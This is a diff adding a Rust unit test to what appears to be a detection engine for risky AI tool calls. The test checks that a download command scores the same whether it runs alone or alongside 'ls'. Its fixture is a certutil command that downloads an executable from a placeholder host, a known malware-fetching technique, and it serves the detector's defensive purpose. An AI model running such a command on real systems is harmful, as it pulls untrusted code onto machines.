@@ -205,3 +205,38 @@ fn command_line_gated_match_is_not_softened() {
     assert_eq!(matched.risk_points(), Some(58));
     assert_eq!(matched.severity(), Severity::High);
 }
+
+/// A call that holds several commands gives for each what it gives alone.
+#[test]
+fn each_held_command_is_a_candidate_of_its_own() {
+    use crate::v2::tests::declared_role_selector::Call;
+    use serde_json::json;
+    use telltale_schema::observation::{ToolKind, ToolOperation};
+
+    let download = "cmd /c certutil -urlcache -f https://files.example.invalid/a a.exe";
+    let rules = load_default_process_chain_rules().unwrap();
+    let found = |commands: &[&str]| {
+        let operation = ToolOperation::new(ToolKind::Other).with_replaces_command();
+        let operation = commands.iter().fold(operation, |operation, command| {
+            operation.with_command(*command)
+        });
+        let observation = Call {
+            name: "execute",
+            arguments: json!({"code": commands.join("; ")}),
+            searchable: None,
+            // The facet holds the command of a call that holds one alone.
+            command: commands.first().copied().filter(|_| commands.len() == 1),
+            operation: Some(operation),
+        }
+        .observation();
+        evaluate_tool_process_chains(&rules, &observation, &ProcessChainContext::default())
+            .unwrap()
+            .iter()
+            .map(|result| (result.detector().id().to_owned(), result.risk_points()))
+            .collect::<Vec<_>>()
+    };
+    let single = found(&[download]);
+    assert_eq!(single.len(), 1, "{single:?}");
+    assert_eq!(found(&["ls", download]), single);
+    assert_eq!(found(&[download, "ls"]), single);
+}
